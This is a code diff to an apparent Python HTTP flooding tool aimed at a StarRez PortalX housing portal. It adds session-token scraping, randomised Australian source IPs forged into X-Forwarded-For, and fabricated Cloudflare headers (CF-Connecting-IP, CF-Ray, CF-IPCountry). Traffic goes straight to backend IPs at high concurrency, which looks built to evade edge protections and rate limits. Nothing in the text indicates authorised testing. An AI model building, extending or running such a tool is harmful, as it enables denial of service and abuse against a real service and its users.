@@ -5,17 +5,29 @@ from __future__ import annotations
 import argparse, asyncio, random, re, signal, sys, time
 from collections import Counter, deque
 from pathlib import Path
+from uuid import uuid4
 
 from curl_cffi.const import CurlOpt
 from curl_cffi.requests import AsyncSession
 
 DEFAULT_HOST = ""
-TOKEN_RE = re.compile(r"(?!)")
-URLTOK_RE = re.compile(r"(?!)")
-NO_POST_PREFIXES = ("/",)
+DEFAULT_BASE = "/StarRezPortalX/"
+DEFAULT_TOKEN_RE = r"/StarRezPortalX/([A-Za-z0-9]{6,})/"
+DEFAULT_URLTOK_RE = r"[?&]UrlToken=([A-Za-z0-9%+/\-=_]+)"
+DEFAULT_NO_POST = ("/StarRezPortalX/File/", "/StarRezPortalX/PortalX/", "/StarRezPortalX/Login")
+AU_PREFIX = (1, 27, 49, 101, 110, 120, 139, 175, 203)
+
+TOKEN_RE = re.compile(DEFAULT_TOKEN_RE)
+URLTOK_RE = re.compile(DEFAULT_URLTOK_RE)
+NO_POST_PREFIXES: tuple[str, ...] = DEFAULT_NO_POST
 
 STOP = False
 LAT: deque = deque(maxlen=20000)
+
+
+def fake_ip() -> str:
+    return (f"{random.choice(AU_PREFIX)}.{random.randint(1, 254)}"
+            f".{random.randint(1, 254)}.{random.randint(1, 254)}")
 
 
 def is_timeout(e: Exception) -> bool:
@@ -26,7 +38,7 @@ class Backend:
     def __init__(self, ip: str, weight: int):
         self.ip = ip
         self.weight = weight
-        self.base = "/"
+        self.base = ARGS.base
         self.sessions: list[tuple[str, str, float]] = []
         self.fails = 0
         self.dead_until = 0.0
@@ -51,6 +63,7 @@ class Backend:
         h = {
             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
             "Accept-Language": "en-AU,en;q=0.9",
+            "Referer": f"https://{ARGS.host}{ARGS.base}",
             "Cache-Control": "no-cache",
             "Pragma": "no-cache",
         }
@@ -58,6 +71,14 @@ class Backend:
             h["Content-Length"] = "0"
         if close:
             h["Connection"] = "close"
+        if ARGS.forward_header:
+            ip = fake_ip()
+            h[ARGS.forward_header] = ip
+            h["CF-IPCountry"] = "AU"
+            h["CF-Ray"] = f"{uuid4().hex[:16]}-MEL"
+            h["CF-Visitor"] = '{"scheme":"https"}'
+            if not ARGS.edge:
+                h["CF-Connecting-IP"] = ip
         return h
 
     def open_sessions(self) -> None:
@@ -299,6 +320,16 @@ if __name__ == "__main__":
     p.add_argument("-b", "--backends", default="backends.txt")
     p.add_argument("-t", "--targets", default="targets.txt")
     p.add_argument("--host", default=DEFAULT_HOST)
+    p.add_argument("--base", default=DEFAULT_BASE,
+                   help="path prefix every request starts from")
+    p.add_argument("--token-re", default=DEFAULT_TOKEN_RE,
+                   help="regex capturing the session token from the redirect Location")
+    p.add_argument("--urltoken-re", default=DEFAULT_URLTOK_RE,
+                   help="regex capturing the UrlToken from the redirect Location")
+    p.add_argument("--no-post-prefix", action="append", default=None,
+                   help="path prefix never sent as POST; repeatable, empty list allows all")
+    p.add_argument("--forward-header", default="X-Forwarded-For",
+                   help="header to forge with a random address; empty disables")
     p.add_argument("-c", "--conns", type=int, default=600)
     p.add_argument("-s", "--sessions", type=int, default=20)
     p.add_argument("-d", "--duration", type=int, default=60)
@@ -315,6 +346,13 @@ if __name__ == "__main__":
     ARGS = p.parse_args()
     if not ARGS.host:
         p.error("no target configured")
+    if not ARGS.base.startswith("/"):
+        p.error("--base must start with /")
+    if not ARGS.base.endswith("/"):
+        ARGS.base += "/"
+    TOKEN_RE = re.compile(ARGS.token_re)
+    URLTOK_RE = re.compile(ARGS.urltoken_re)
+    NO_POST_PREFIXES = tuple(ARGS.no_post_prefix or DEFAULT_NO_POST)
     signal.signal(signal.SIGTERM, _sig)
     signal.signal(signal.SIGINT, _sig)
     sys.exit(asyncio.run(run()))
